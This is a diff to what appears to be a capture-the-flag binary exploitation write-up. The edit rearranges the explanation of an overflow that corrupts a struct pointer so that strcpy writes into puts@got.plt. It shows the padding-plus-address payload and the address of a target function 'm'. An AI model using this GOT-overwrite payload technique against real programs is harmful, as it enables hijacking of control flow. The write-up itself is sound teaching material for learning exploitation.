@@ -274,7 +274,7 @@ This is the runtime-resolved address for `puts()`.
 
 ---
 
-## Step 5 – Build Arbitrary Write Primitive
+## Step 5 – Build payloads
 
 The exploit works in two stages:
 
@@ -282,19 +282,21 @@ The exploit works in two stages:
 
 `argv[1]` overflows Buffer 1 and overwrites the pointer in Struct 2.
 
-Payload:
-
-```text
-00001111222233334444\x28\x99\x04\x08
-```
-
 ### Payload Breakdown
+
+The target address must match the memory layout requirements of the local x86 32-bit architecture.
 
 | Component | Purpose |
 |---|---|
 | `00001111222233334444` | Padding to reach adjacent structure (20 bytes) |
 | `\x28\x99\x04\x08` | Address of `puts@got.plt` |
 
+
+Payload:
+
+```text
+00001111222233334444\x28\x99\x04\x08
+```
 After the overflow:
 
 ```text
@@ -311,15 +313,15 @@ The program later executes:
 strcpy(struct2->pointer, argv[2]);
 ```
 
-Because the pointer was corrupted, `argv[2]` is written directly into the GOT entry.
+Because the pointer was corrupted, `argv[2]` is written directly into the GOT entry. Writing a address of the function `<m>` will make the program execute function `<m>`instead of puts  
+
+The target address must match the memory layout requirements of the local x86 32-bit architecture.
 
 Payload:
 
 ```text
 \xf4\x84\x04\x08
 ```
-
-This is the address of function `<m>`.
 
 ---
 
